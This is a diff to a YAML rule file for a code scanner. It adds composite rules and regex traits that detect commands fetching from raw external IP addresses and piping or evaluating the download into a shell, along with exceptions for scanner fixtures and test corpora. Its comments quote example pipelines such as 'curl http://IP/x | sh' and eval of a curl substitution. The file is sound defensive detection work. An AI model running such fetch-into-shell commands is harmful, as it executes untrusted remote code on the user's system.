@@ -6,54 +6,130 @@ defaults:
   attack: T1105,T1059.004
 
 composite_rules:
-  # Two narrow variants share one matcher and split the bundled security-rule
-  # suppressions between shell-like scripts and source files. Each keeps the
-  # suppressions that can actually fire on files in its scope, so neither
-  # exceeds the written or expanded suppression limits with the full union
-  # of both scopes.
+  - id: download-command-scanner-context
+    desc: Scanner package carries command examples
+    crit: exception
+    for: [rust, yaml, shell, javascript, python, powershell, ruby, archives, go_module, go.mod, markdown]
+    scope: file
+    any:
+      - id: metadata/package/testing/security-tests/scanner/cases::rust-scanner-fixture-context
+      - id: metadata/format/security-corpus/detection-catalog::event-detection-test-data
+      - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-fixture-context
+      - id: well-known/tool/detection/spoor::spoor-scanner-context
+      - id: well-known/tool/detection/toolgraph::inert-analyzer-test-context
+      - id: metadata/package/documentation/security-testing/review::markdown-tool-security-scan-report-context
+      - id: metadata/package/documentation/security-testing/review::json-tool-security-scan-report-context
+
+  - id: source-download-command-scanner-context
+    desc: Source module contains scanner command test data
+    crit: exception
+    for: [javascript]
+    scope: file
+    any:
+      - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-nested-script-member
+      - id: well-known/tool/detection/spoor::spoor-scanner-context
+
+  # A single command segment fetching from a raw external IPv4 URL and handing
+  # the response straight to a shell: piped (`curl http://IP/x | sh`,
+  # `| sudo bash`), command-substituted (`sh -c "$(curl http://IP/x)"`), or
+  # eval'd (`eval "$(curl http://IP/x)"`). Requiring both the raw-IP URL and
+  # the shell sink inside one segment prevents minified bundles from pairing a
+  # named-host installer (`curl https://deb.nodesource.com/... | bash`) with an
+  # unrelated raw-IP health or metadata check (`curl http://100.100.100.200/...`)
+  # thousands of bytes away on the same source line.
+  - id: raw-ip-fetch-into-shell-command
+    desc: Raw-IP fetch piped or substituted into shell
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python]
+    any:
+      - id: raw-ip-fetch-pipe-shell-command
+      - id: raw-ip-elevated-shell-pipe
+      - id: raw-ip-shell-c-subst-fetch-command
+      - id: raw-ip-shell-eval-subst-fetch-command
+
+  - id: raw-ip-fetch-pipe-shell-command
+    desc: Raw-IP fetch piped into shell
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python, -go, -rust, -java]
+    near_lines: 0
+    all:
+      - id: raw-ip-fetch-pipe-shell-text
+    any:
+      - id: micro-behaviors/process/deploy/interpreter-stdin/network::curl-pipe-sh-command
+      - id: micro-behaviors/process/deploy/interpreter-stdin/network::shell-pipes-downloaded-script
+
+  - id: raw-ip-elevated-shell-pipe
+    desc: Raw-IP fetch piped into elevated shell
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python, -go, -rust, -java]
+    near_lines: 0
+    all:
+      - id: raw-ip-fetch-pipe-elevated-shell-text
+    any:
+      - id: micro-behaviors/process/deploy/interpreter-stdin/network::shell-pipes-downloaded-script
+      - id: metadata/lang/source/syntax/command/download::fetch-pipe-sudo-shell-text
+
+  - id: raw-ip-shell-c-subst-fetch-command
+    desc: Shell -c runs raw-IP fetch substitution
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python]
+    near_lines: 0
+    all:
+      - id: raw-ip-shell-c-subst-fetch-text
+      - id: micro-behaviors/process/create/shell/command-mode::shell-c-command-substitution-fetch
+
+  - id: raw-ip-shell-eval-subst-fetch-command
+    desc: Shell eval runs raw-IP fetch substitution
+    crit: notable
+    conf: 0.96
+    for: [scripts, -python]
+    near_lines: 0
+    all:
+      - id: raw-ip-shell-eval-subst-fetch-text
+      - id: micro-behaviors/process/interpreter/eval/direct::shell-eval-fetch-substitution
+
+  # Keep source-language contexts separate: Rust scanners, Go detector tests,
+  # and JavaScript catalogs supply different proofs that commands are data.
+  # Shell leaves also retain context from their enclosing source files.
   - id: untrusted-host-fetch-into-shell
     desc: Raw-IP fetch and shell execution clues
     crit: hostile
     conf: 0.96
     for: [scripts, -python]
+    # Quoted leaves retain test context from their enclosing source file.
     # Keep the clue visible on moderation tests and their extracted strings.
     downgrade:
       scope: file-or-parent
       any:
-        - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-scanner-context
         - id: metadata/package/testing/security-tests/labeled-verdict::js-moderation-payload-unit-test
+        - id: metadata/package/testing/security-tests/scanner/fixture::annotated-nonexecuting-attack-corpus
         - type: path
           regex: '(^|[\\/])tests[\\/]fixtures[\\/]'
     near_lines: 1
     all:
       - id: micro-behaviors/communications/url/host/http::downloader-raw-ipv4-host
-    any:
-      # Do not use the directory selector here: it also includes
-      # download-pipe-null-redirection, which is a curl health check with no
-      # downloaded content executed by a shell.
-      - id: micro-behaviors/process/deploy/interpreter-stdin/network::curl-pipe-sh-command
-      - id: micro-behaviors/process/deploy/interpreter-stdin/network::shell-pipes-downloaded-script
-      - id: micro-behaviors/process/create/shell/command-mode::shell-c-command-substitution-fetch
-      - id: micro-behaviors/process/interpreter/eval/direct::shell-eval-fetch-substitution
-      - id: metadata/lang/source/syntax/command/download::fetch-pipe-sudo-shell-text
+      - id: raw-ip-fetch-into-shell-command
     # Labeled scanner attack corpora and scanner fixtures quote these
     # shell pipelines as evaluation data. A pytest payload replay and a Go
     # detector payload table quote the same pipelines as inert data: one
     # suppression set per file-type shape keeps both rules under the
     # expansion limit.
     unless:
-      - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-fixture-label
-      - id: metadata/package/testing/security-tests/scanner/fixture::inert-scanner-attack-corpus
-      - id: metadata/package/testing/presence/harness/aggregate::verified-python-test-file
+      - id: well-known/tool/detection/spoor::spoor-demo-fixture
       - id: metadata/package/testing/harness/unit::go-test-without-process-launch
-      - id: metadata/package/testing/corpus/trajectory::agent-security-benchmark-data
+      - id: metadata/package/testing/presence/harness/aggregate::pytest-module-on-test-path
+      - id: download-command-scanner-context
+      - id: metadata/parent/manifests::json
       - id: metadata/package/testing/assertion::node-install-command-test-data
-      # A detection-rule table quotes this pipeline as its case data.
   - id: untrusted-host-fetch-into-shell-source
     desc: Raw-IP fetch and shell execution clues
     crit: hostile
     conf: 0.96
-    for: [source, -python]
+    for: [source, -python, -rust, -go]
     downgrade:
       scope: archive
       all:
@@ -62,29 +138,134 @@ composite_rules:
     near_lines: 1
     all:
       - id: micro-behaviors/communications/url/host/http::downloader-raw-ipv4-host
-    any:
-      - id: micro-behaviors/process/deploy/interpreter-stdin/network::curl-pipe-sh-command
-      - id: micro-behaviors/process/deploy/interpreter-stdin/network::shell-pipes-downloaded-script
-      - id: micro-behaviors/process/create/shell/command-mode::shell-c-command-substitution-fetch
-      - id: micro-behaviors/process/interpreter/eval/direct::shell-eval-fetch-substitution
-      - id: metadata/lang/source/syntax/command/download::fetch-pipe-sudo-shell-text
-    # A Go detector test table quotes these download examples as inert
-    # payload rows, and labeled test corpora quote them as evaluation
-    # data.
+      - id: raw-ip-fetch-into-shell-command
+    # Content-bound detector tests and labelled catalogs quote commands as data.
     unless:
-      - id: metadata/package/testing/harness/unit::go-test-without-process-launch
+      - id: source-download-command-scanner-context
+      - id: metadata/parent/manifests::json
       - id: metadata/package/testing/security-tests/scanner/fixture::labeled-testdata-attack-corpus
       - id: metadata/package/testing/corpus/trajectory::agent-security-benchmark-data
-      - id: metadata/package/testing/corpus/security-command-examples::inert-security-command-examples
+      - id: metadata/package/testing/corpus/security-command-examples::source-security-command-examples
       - id: metadata/package/testing/harness/unit::javascript-vitest-unit-test-context
       - id: metadata/package/testing/assertion::node-install-command-test-data
-      # A detection-rule table quotes this pipeline as its case data.
-      - id: metadata/format/security-corpus/detection-tables::inline-detection-expectation-table
+
+  - id: untrusted-host-fetch-into-shell-go
+    desc: Raw-IP fetch and shell execution clues
+    crit: hostile
+    conf: 0.96
+    for: [go]
+    downgrade:
+      scope: archive
+      all:
+        - type: path
+          regex: '(^|[\\/])tests[\\/]fixtures[\\/]'
+    near_lines: 1
+    all:
+      - id: micro-behaviors/communications/url/host/http::downloader-raw-ipv4-host
+      - id: raw-ip-fetch-into-shell-command
+    # Content-bound detector tests and labelled catalogs quote commands as data.
+    unless:
+      - id: metadata/package/testing/harness/unit::go-test-without-process-launch
+      - id: metadata/package/testing/corpus/trajectory::agent-security-benchmark-data
+      - id: well-known/tool/detection/spoor::spoor-scanner-context
+      - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-fixture-context
+
+  - id: untrusted-host-fetch-into-shell-rust
+    desc: Raw-IP fetch and shell execution clues
+    crit: hostile
+    conf: 0.96
+    for: [rust]
+    downgrade:
+      scope: archive
+      all:
+        - type: path
+          regex: '(^|[\\/])tests[\\/]fixtures[\\/]'
+    near_lines: 1
+    all:
+      - id: micro-behaviors/communications/url/host/http::downloader-raw-ipv4-host
+      - id: raw-ip-fetch-into-shell-command
+    # Content-bound detector tests and labelled catalogs quote commands as data.
+    unless:
+      - id: metadata/package/testing/security-tests/scanner/cases::rust-scanner-fixture-context
+      - id: well-known/tool/detection/spoor::spoor-scanner-context
+      - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-fixture-context
 
 # The same pipeline as an npm lifecycle hook, which npm runs unprompted on
 # install. One pipeline segment: curl or wget names an external IPv4 URL and
 # its output is piped to a shell. Private ranges are internal mirrors.
 traits:
+  - id: raw-ip-fetch-pipe-shell-text
+    desc: Downloader pipes raw-IP URL into shell
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python, -go, -rust, -java]
+    if:
+      type: text
+      exclude_comments: true
+      regex: '(?i)\b(?:curl|wget)\s[^;&|\n]{0,80}://([\d.]{7,15})[:/][^;&|\n]{0,80}\|\s*\S*sh\b'
+      is: valid_ip
+    not:
+      - regex: '://(127|10|0)\.'
+      - regex: '://192\.168\.'
+      - regex: '://172\.(1[6-9]|2\d|3[01])\.'
+      - regex: '://169\.254\.'
+      - regex: '://100\.100\.100\.200[:/]'
+      - regex: '://(1\.[01]\.[01]\.1|8\.8\.[48]\.[48]|9\.9\.9\.9)[:/]'
+
+  - id: raw-ip-fetch-pipe-elevated-shell-text
+    desc: Downloader pipes raw-IP URL into sudo
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python, -go, -rust, -java]
+    if:
+      type: text
+      exclude_comments: true
+      regex: '\b(?:curl|wget)\s[^;&|\n]{0,55}://([\d.]{7,15})[:/][^;&|\n]{0,55}\|\s*(?:sudo|nohup)\s'
+      case_insensitive: true
+      is: valid_ip
+    not:
+      - regex: '://(127|10|0)\.'
+      - regex: '://192\.168\.'
+      - regex: '://172\.(1[6-9]|2\d|3[01])\.'
+      - regex: '://169\.254\.'
+      - regex: '://100\.100\.100\.200[:/]'
+      - regex: '://(1\.[01]\.[01]\.1|8\.8\.[48]\.[48]|9\.9\.9\.9)[:/]'
+
+  - id: raw-ip-shell-c-subst-fetch-text
+    desc: Shell -c runs raw-IP fetch substitution
+    crit: notable
+    conf: 0.96
+    for: [scripts, source, -python]
+    if:
+      type: text
+      exclude_comments: true
+      regex: '\b\w{0,4}sh\s+-c\s+["'']?.{0,16}\$\(\s*(?:curl|wget)\s[^)\n]{0,65}://([\d.]{7,15})[:/]'
+      is: valid_ip
+    not:
+      - regex: '://(127|10|0)\.'
+      - regex: '://192\.168\.'
+      - regex: '://172\.(1[6-9]|2\d|3[01])\.'
+      - regex: '://169\.254\.'
+      - regex: '://100\.100\.100\.200[:/]'
+      - regex: '://(1\.[01]\.[01]\.1|8\.8\.[48]\.[48]|9\.9\.9\.9)[:/]'
+
+  - id: raw-ip-shell-eval-subst-fetch-text
+    desc: Shell eval runs raw-IP fetch substitution
+    crit: notable
+    conf: 0.96
+    for: [scripts, -python]
+    if:
+      type: text
+      exclude_comments: true
+      regex: '(?:^|[;&|]\s*)eval\s+["'']?\$\(\s*(?:curl|wget)\s[^)\n]{0,85}://([\d.]{7,15})[:/]'
+      is: valid_ip
+    not:
+      - regex: '://(127|10|0)\.'
+      - regex: '://192\.168\.'
+      - regex: '://172\.(1[6-9]|2\d|3[01])\.'
+      - regex: '://169\.254\.'
+      - regex: '://100\.100\.100\.200[:/]'
+      - regex: '://(1\.[01]\.[01]\.1|8\.8\.[48]\.[48]|9\.9\.9\.9)[:/]'
   - id: preinstall-raw-ip-fetch-into-shell
     desc: npm preinstall pipes raw-IP download to shell
     crit: hostile
